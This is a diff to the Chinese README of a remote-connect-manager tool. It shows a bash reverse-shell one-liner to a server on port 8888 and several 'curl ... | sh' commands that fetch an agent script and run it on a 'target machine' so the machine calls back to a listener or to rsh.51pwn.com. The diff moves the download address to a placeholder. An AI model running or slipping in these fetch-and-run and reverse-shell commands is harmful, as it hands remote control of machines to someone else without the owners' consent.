@@ -291,18 +291,18 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 **GitHub 侧**：面板里填账号 / 仓库（留空自动随机）后点「一键启动并回连」，工作流会自动安装 cloudflared、经隧道回连；多个 runner 同时运行会得到多个互不干扰的网页终端。
 
-**从任意机器回连（不需要 GitHub）**：面板「远程一键回连」区块点「启动监听」，然后在目标机器上执行：
+**从任意机器回连（不需要 GitHub）**：面板「远程一键回连」区块点「启动监听」，面板里会直接给出当前服务地址对应的命令。`<RCM>` 换成目标机器能访问到的地址（例如 `http://192.168.1.10:8088`）；海外网络也可用 GitHub 地址 `https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh`。
 
 ```bash
 # 默认（rsh.51pwn.com）
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh | sh
+curl -fsSL <RCM>/rsh-agent.sh | sh
 
 # 自定义域名 / 本地临时端口：环境变量要写在管道右侧，传给 sh
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh \
+curl -fsSL <RCM>/rsh-agent.sh \
   | RSH_HOST=rsh.51pwn.com RSH_PORT=24433 sh
 
 # 域名启用了 Cloudflare Access 时
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh \
+curl -fsSL <RCM>/rsh-agent.sh \
   | CF_ACCESS_CLIENT_ID=<id> CF_ACCESS_CLIENT_SECRET=<secret> sh
 ```
 
